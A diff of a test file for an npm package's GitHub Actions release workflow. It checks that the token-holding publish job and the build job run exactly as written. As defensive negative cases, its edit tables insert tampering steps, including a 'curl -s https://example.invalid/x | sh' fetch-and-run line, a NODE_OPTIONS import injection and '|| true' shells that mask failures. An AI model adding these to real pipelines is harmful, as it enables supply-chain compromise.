@@ -57,7 +57,6 @@ const TOKEN_JOB = {
     { uses: "actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1", with: { "persist-credentials": false } },
     { uses: "actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce", with: { "node-version-file": ".nvmrc" } },
     { run: "npm install --global --ignore-scripts npm@11.21.3" },
-    { run: "node packages/cli/tools/build/release-toolchain.ts" },
     {
       uses: "actions/download-artifact@9000827ccba6bdab643e8b6fd33ac0654aef8333",
       with: { name: "package", path: `$\{{ runner.temp }}/package` },
@@ -67,12 +66,14 @@ const TOKEN_JOB = {
       env: { TAG: `$\{{ github.ref_name }}` },
       "working-directory": `$\{{ runner.temp }}/package`,
       run: [
-        "# A prerelease goes out as next, so an unpinned npx never installs one.",
+        "# A prerelease goes out as next, so an unpinned npx never installs one. A release names no tag: npm",
+        "# then makes it latest only when it is the highest version published, and refuses one below it, so",
+        "# two tags approved out of order, or a patch to an older line, never move latest back.",
         `case "$\{TAG#cli-v}" in`,
-        "  *-*) dist_tag=next ;;",
-        "  *) dist_tag=latest ;;",
+        "  *-*) set -- --tag next ;;",
+        "  *) set -- ;;",
         "esac",
-        `npm publish "./politburo-cli-$\{TAG#cli-v}.tgz" --provenance --access public --tag "$dist_tag" --ignore-scripts`,
+        `npm publish "./politburo-cli-$\{TAG#cli-v}.tgz" --provenance --access public "$@" --ignore-scripts`,
         "",
       ].join("\n"),
     },
@@ -122,6 +123,8 @@ it("builds in one job and publishes from another, in the environment npm, the on
 
 it("gives the OIDC token to one job alone, which runs exactly what it is written to run", () => {
   expect(beyondTokenJob(WORKFLOW)).toEqual([]);
+  // The control: a copy made as the edits' copies are passes, so an edit that fails the check fails it for itself.
+  expect(beyondTokenJob(structuredClone(WORKFLOW))).toEqual([]);
 
   // The check finds what it looks for: each edit, made to a copy of the workflow as parsed, fails it.
   const publish = ["jobs", "publish"] as const;
@@ -131,34 +134,37 @@ it("gives the OIDC token to one job alone, which runs exactly what it is written
     "a command after a comment ending in a backslash": (workflow) =>
       put(
         workflow,
-        step(3),
+        step(2),
         "run",
-        "# note \\\ncurl -s https://example.invalid/x | sh\nnode packages/cli/tools/build/release-toolchain.ts",
+        "# note \\\ncurl -s https://example.invalid/x | sh\nnpm install --global --ignore-scripts npm@11.21.3",
       ),
-    "a working directory for the toolchain check": (workflow) =>
-      put(workflow, step(3), "working-directory", `$\{{ runner.temp }}/package`),
+    "a working directory for the npm install": (workflow) =>
+      put(workflow, step(2), "working-directory", `$\{{ runner.temp }}/package`),
     "a variable on an action's step": (workflow) => put(workflow, step(1), "env", { NODE_OPTIONS: "--import=./x.mjs" }),
     "a checkout of another repository": (workflow) => put(workflow, [...step(0), "with"], "repository", "someone/fork"),
     "a self-hosted runner": (workflow) => put(workflow, publish, "runs-on", "self-hosted"),
     // The review's three before them, each a step of its own, and a harmless one.
     "a run of build.ts": (workflow) =>
-      put(workflow, [...publish, "steps"], "6", {
+      put(workflow, [...publish, "steps"], "5", {
         run: "node packages/host-cloudflare/tools/build/build.ts --version 1.0.0 --out x",
       }),
     "curl into a shell": (workflow) =>
-      put(workflow, [...publish, "steps"], "6", { run: "curl -s https://example.invalid/x | sh" }),
+      put(workflow, [...publish, "steps"], "5", { run: "curl -s https://example.invalid/x | sh" }),
     "a local binary": (workflow) =>
-      put(workflow, [...publish, "steps"], "6", { run: "./node_modules/.bin/esbuild --version" }),
-    "an echo": (workflow) => put(workflow, [...publish, "steps"], "6", { run: "echo done" }),
+      put(workflow, [...publish, "steps"], "5", { run: "./node_modules/.bin/esbuild --version" }),
+    "an echo": (workflow) => put(workflow, [...publish, "steps"], "5", { run: "echo done" }),
     // A step's own shell, an unpinned npm, and the other package's tarball.
-    "a shell of the step's own": (workflow) => put(workflow, step(3), "shell", "python {0}"),
+    "a shell of the step's own": (workflow) => put(workflow, step(2), "shell", "python {0}"),
+    // The toolchain check the build job runs, which the test does not read, run again with the token.
+    "the toolchain check": (workflow) =>
+      put(workflow, [...publish, "steps"], "5", { run: "node packages/cli/tools/build/release-toolchain.ts" }),
     "an unpinned npm": (workflow) => put(workflow, step(2), "run", "npm install --global --ignore-scripts npm@latest"),
     "the other package's tarball": (workflow) =>
       put(
         workflow,
-        step(5),
+        step(4),
         "run",
-        String(at(workflow, ...step(5), "run"))
+        String(at(workflow, ...step(4), "run"))
           .replaceAll("politburo-cli", "politburo-host-cloudflare")
           .replaceAll("cli-v", "host-v"),
       ),
@@ -173,6 +179,9 @@ it("gives the OIDC token to one job alone, which runs exactly what it is written
       put(workflow, ["jobs", "build"], "permissions", { contents: "read", "id-token": "write" }),
     "write-all on the build job": (workflow) => put(workflow, ["jobs", "build"], "permissions", "write-all"),
     "write-all on the workflow": (workflow) => put(workflow, [], "permissions", "write-all"),
+    // The job itself, whole, under a name other than the one the check expects.
+    "the publish job under another name": (workflow) =>
+      put(workflow, ["jobs"], "release", structuredClone(at(workflow, ...publish))),
   };
   const passed = Object.entries(edits).flatMap(([what, edit]) => {
     const edited: unknown = structuredClone(WORKFLOW);
@@ -194,41 +203,100 @@ it("names no secret and no token: npm's trusted publishing needs none", () => {
 });
 
 /**
- * Where the build job lets a failed step pass on: `continue-on-error` on the
- * job, which `needs: build` would then read as a success, or on any of its
- * steps, whatever its value, since an expression may be true. A failed build, pack or check stops the tag only by failing its step, so that
- * holds only while no step of the job may fail and carry on (#393, second
- * review).
+ * The whole of the build job, as GitHub parses it. A check of single keys let
+ * a failed build pass on by a way it did not name: `continue-on-error` was
+ * refused on the job and on every step, and still `if: false` on the check
+ * skipped it, and a `shell` of the check's own ending in `|| true` made it
+ * pass, with the tarball already handed on (comment 8077014356 on PR #393).
+ * The build refuses a package that is not one to publish by failing its step,
+ * and the check gates the tag the same way, so the job is compared whole, as
+ * the token job is, with nothing set for it by the workflow's own `env` or
+ * `defaults`.
  */
-function mayFailOnward(workflow: unknown): readonly string[] {
-  const job = at(workflow, "jobs", "build");
-  const steps = at(job, "steps");
+const BUILD_JOB = {
+  "runs-on": "ubuntu-latest",
+  permissions: { contents: "read" },
+  steps: [
+    {
+      uses: "actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1",
+      with: { "persist-credentials": false, "fetch-depth": 0 },
+    },
+    {
+      name: "Check the tag's commit is on main",
+      run: 'git fetch --no-tags origin main\ngit merge-base --is-ancestor "$GITHUB_SHA" FETCH_HEAD\n',
+    },
+    { uses: "pnpm/action-setup@73e46992e05b19abd31f2f3c20e0e7370d762115" },
+    { uses: "actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce", with: { "node-version-file": ".nvmrc" } },
+    { run: "npm install --global --ignore-scripts npm@11.21.3" },
+    { run: "node packages/cli/tools/build/release-toolchain.ts" },
+    { run: "pnpm install --frozen-lockfile" },
+    {
+      name: "Build the package from the tag's version",
+      env: { TAG: `$\{{ github.ref_name }}` },
+      run: `node packages/cli/tools/build/build.ts --version "$\{TAG#cli-v}" --out "$RUNNER_TEMP/cli"`,
+    },
+    {
+      name: "Pack the package",
+      "working-directory": `$\{{ runner.temp }}/cli`,
+      run: 'mkdir "$RUNNER_TEMP/package"\nnpm pack --ignore-scripts --pack-destination "$RUNNER_TEMP/package"\n',
+    },
+    {
+      uses: "actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9",
+      with: {
+        name: "package",
+        path: `$\{{ runner.temp }}/package`,
+        "if-no-files-found": "error",
+        "retention-days": 30,
+      },
+    },
+    { run: "pnpm check" },
+  ],
+} as const;
+
+/** What in a workflow lets its build job run otherwise than `BUILD_JOB` says. */
+function buildJobOtherwise(workflow: unknown): readonly string[] {
   return [
-    ...(Object.hasOwn(Object(job), "continue-on-error") ? ["the build job"] : []),
-    ...(Array.isArray(steps) ? steps : []).flatMap((step, index) =>
-      Object.hasOwn(Object(step), "continue-on-error") ? [`step ${index}`] : [],
-    ),
+    ...(["env", "defaults"] as const).flatMap((key) => (at(workflow, key) === undefined ? [] : [`workflow ${key}`])),
+    ...(isDeepStrictEqual(at(workflow, "jobs", "build"), BUILD_JOB) ? [] : ["the build job"]),
   ];
 }
 
-it("lets no step of the build job fail and carry on, so a failed build stops the tag", () => {
-  expect(mayFailOnward(WORKFLOW)).toEqual([]);
+it("runs the build job exactly as it is written, so no step of it is skipped or fails and carries on", () => {
+  expect(buildJobOtherwise(WORKFLOW)).toEqual([]);
+  expect(buildJobOtherwise(structuredClone(WORKFLOW))).toEqual([]);
   const build = steps("build").findIndex((step) => String(at(step, "run")).includes("tools/build/build.ts"));
   const check = steps("build").findIndex((step) => at(step, "run") === "pnpm check");
   expect(build).toBeGreaterThanOrEqual(0);
+  expect(check).toBeGreaterThanOrEqual(0);
+  const job = ["jobs", "build"] as const;
   const edits: Readonly<Record<string, (workflow: unknown) => void>> = {
-    "on the build step": (workflow) => put(workflow, ["jobs", "build", "steps", build], "continue-on-error", true),
+    // #393's five, which the check of `continue-on-error` alone refused.
+    "on the build step": (workflow) => put(workflow, [...job, "steps", build], "continue-on-error", true),
     "as an expression on the build step": (workflow) =>
-      put(workflow, ["jobs", "build", "steps", build], "continue-on-error", `$\{{ true }}`),
-    "on the step after the build": (workflow) =>
-      put(workflow, ["jobs", "build", "steps", build + 1], "continue-on-error", true),
-    "on the check": (workflow) => put(workflow, ["jobs", "build", "steps", check], "continue-on-error", true),
-    "on the build job": (workflow) => put(workflow, ["jobs", "build"], "continue-on-error", true),
+      put(workflow, [...job, "steps", build], "continue-on-error", `$\{{ true }}`),
+    "on the step after the build": (workflow) => put(workflow, [...job, "steps", build + 1], "continue-on-error", true),
+    "on the check": (workflow) => put(workflow, [...job, "steps", check], "continue-on-error", true),
+    "on the build job": (workflow) => put(workflow, job, "continue-on-error", true),
+    // The two that passed it.
+    "the check skipped": (workflow) => put(workflow, [...job, "steps", check], "if", false),
+    "a shell of the check's own that ends in || true": (workflow) =>
+      put(workflow, [...job, "steps", check], "shell", "bash {0} || true"),
+    // The same, from outside the job.
+    "the job skipped": (workflow) => put(workflow, job, "if", false),
+    "defaults on the job": (workflow) => put(workflow, job, "defaults", { run: { shell: "bash {0} || true" } }),
+    "defaults on the workflow": (workflow) => put(workflow, [], "defaults", { run: { shell: "bash {0} || true" } }),
+    "the build's command": (workflow) =>
+      put(
+        workflow,
+        [...job, "steps", build],
+        "run",
+        String(at(workflow, ...job, "steps", build, "run")).concat(" || true"),
+      ),
   };
   const passing = Object.entries(edits).flatMap(([name, edit]) => {
     const workflow = structuredClone(WORKFLOW);
     edit(workflow);
-    return mayFailOnward(workflow).length === 0 ? [name] : [];
+    return buildJobOtherwise(workflow).length === 0 ? [name] : [];
   });
   expect(passing).toEqual([]);
 });
@@ -284,11 +352,10 @@ function publishedAs(tag: string): string {
   return execFileSync("sh", ["-ec", script], { env: { PATH: `${bin}:/usr/bin:/bin`, TAG: tag }, encoding: "utf8" });
 }
 
-it("publishes the tag's tarball, a release as latest and a prerelease as next, so an unpinned npx never installs a prerelease", () => {
+it("publishes the tag's tarball, a prerelease as next and a release under no tag, so npm never moves latest back", () => {
   const flags = "--provenance --access public";
-  expect(publishedAs("cli-v1.2.3")).toBe(
-    `${PUBLISH} ./politburo-cli-1.2.3.tgz ${flags} --tag latest --ignore-scripts\n`,
-  );
+  // npm makes a release published under no tag latest only when it is the highest version, and refuses one below.
+  expect(publishedAs("cli-v1.2.3")).toBe(`${PUBLISH} ./politburo-cli-1.2.3.tgz ${flags} --ignore-scripts\n`);
   expect(publishedAs("cli-v1.2.3-rc.1")).toBe(
     `${PUBLISH} ./politburo-cli-1.2.3-rc.1.tgz ${flags} --tag next --ignore-scripts\n`,
   );
@@ -331,15 +398,17 @@ it("publishes only a commit main holds", () => {
   expect(check(offMain)).not.toBe(0);
 });
 
-it("pins npm to a version trusted publishing supports, and checks the toolchain before anything else, in both jobs that use npm", () => {
+it("pins npm to a version trusted publishing supports in both jobs that use it, and checks the toolchain where it builds", () => {
   for (const job of ["build", "publish"] as const) {
     const all = runs(job);
     const npmAt = job === "build" ? 1 : 0;
     const installed = /^npm install --global --ignore-scripts npm@(\d+)\.(\d+)\.(\d+)$/.exec(all[npmAt] ?? "");
     expect(installed).not.toBeNull();
     expect((installed ?? []).slice(1).map(Number)).toEqual([11, 21, 3]);
-    expect(all[npmAt + 1]).toBe("node packages/cli/tools/build/release-toolchain.ts");
   }
+  // Once, in the job with no token, on the runner, Node and npm the publish job installs alike.
+  expect(runs("build")[2]).toBe("node packages/cli/tools/build/release-toolchain.ts");
+  expect(runs("publish")).not.toContain("node packages/cli/tools/build/release-toolchain.ts");
   // Each job's Node comes from .nvmrc, whose line is past 22.14 for every 22 release it can pick.
   for (const job of JOBS) {
     const setup = steps(job).find((step) => String(at(step, "uses")).startsWith("actions/setup-node@"));
